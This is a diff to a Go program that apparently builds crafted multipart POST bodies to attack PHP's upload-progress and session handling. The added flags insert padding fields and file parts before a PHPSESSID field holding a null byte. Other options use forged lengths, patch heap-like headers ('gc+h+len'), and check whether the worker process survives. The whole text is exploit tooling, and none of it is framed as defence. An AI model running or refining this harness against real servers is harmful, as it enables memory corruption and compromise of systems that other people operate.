@@ -59,6 +59,10 @@ type config struct {
 	bBB1    int   // BB1 value length (0 disables)
 	bBF     int   // BF value length (0 disables)
 	bForge  int   // forged length for the page-511 variant
+	bTailN  int   // B: trailing field name length (0 disables)
+	bTailV  int   // B: trailing field value length
+	bFile   int   // B: file part content length (0 disables)
+	bFName  int   // B: file part name length
 	bHdr    int   // 1 = write gc+h+len, 0 = write only the length
 	dump    string
 	check   bool
@@ -184,6 +188,12 @@ func buildB(c config, boundary string) string {
 		}
 		part(&b, boundary, "BF", string(bf))
 	}
+	if c.bTailN > 0 {
+		part(&b, boundary, strings.Repeat("M", c.bTailN), strings.Repeat("v", c.bTailV))
+	}
+	if c.bFile > 0 {
+		filePart(&b, boundary, strings.Repeat("f", c.bFName), "x", strings.Repeat("z", c.bFile))
+	}
 	part(&b, boundary, "PHPSESSID", "\x00")
 	part(&b, boundary, "PHP_SESSION_UPLOAD_PROGRESS", strings.Repeat("p", c.aUlen))
 	b.WriteString("--" + boundary + "--\r\n")
@@ -225,6 +235,10 @@ func main() {
 	flag.IntVar(&c.bBB1, "bbb1", 0, "B: BB1 value length (1048551)")
 	flag.IntVar(&c.bBF, "bbf", 0, "B: BF value length (1041384)")
 	flag.IntVar(&c.bForge, "bforge", 4000, "B: forged length for the BB1/BF variant")
+	flag.IntVar(&c.bTailN, "btn", 0, "B: trailing field name length before PHPSESSID")
+	flag.IntVar(&c.bTailV, "btv", 8, "B: trailing field value length")
+	flag.IntVar(&c.bFile, "bfile", 0, "B: file part content length (0 disables)")
+	flag.IntVar(&c.bFName, "bfn", 8, "B: file part name length")
 	flag.IntVar(&c.bHdr, "bhdr", 1, "B: 1 = patch gc+h+len, 0 = patch only len")
 	flag.StringVar(&c.dump, "dump", "", "write B response here")
 	flag.BoolVar(&c.check, "check", false, "GET before and after B to show the worker survived")
